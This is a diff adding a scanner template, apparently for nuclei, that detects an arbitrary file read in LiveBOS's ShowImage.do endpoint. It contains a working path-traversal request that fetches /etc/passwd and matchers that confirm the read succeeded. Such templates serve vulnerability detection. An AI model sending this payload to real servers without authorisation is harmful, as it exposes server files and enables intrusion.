@@ -1,0 +1,37 @@
+id: livebos-file-read
+name: LiveBOS ShowImage.do - Arbitrary File Read
+author: yusakie
+severity: high
+description: An arbitrary file read vulnerability exists in the LiveBOS ShowImage.do interface, which can be exploited to obtain sensitive files from the server.
+tags:
+- livebos
+- lfi
+- vuln
+- nuclei
+references:
+- https://www.wevul.com/2301.html
+info:
+  imported-from: nuclei
+requests:
+- raw:
+  - 'GET / HTTP/1.1
+
+    Host: {{Host}}
+
+
+    '
+  - 'GET /feed/ShowImage.do;.js.jsp?type=&imgName=../../../../../../../../../../../../../../../etc/passwd HTTP/1.1
+
+    Host: {{Host}}
+
+
+    '
+  redirects: false
+  matchers-condition: or
+  matchers:
+  - type: dsl
+    condition: and
+    dsl:
+    - contains(body_1, "Power by LiveBOS")
+    - regex('root:.*:0', body_2)
+    - status_code_2 == 200
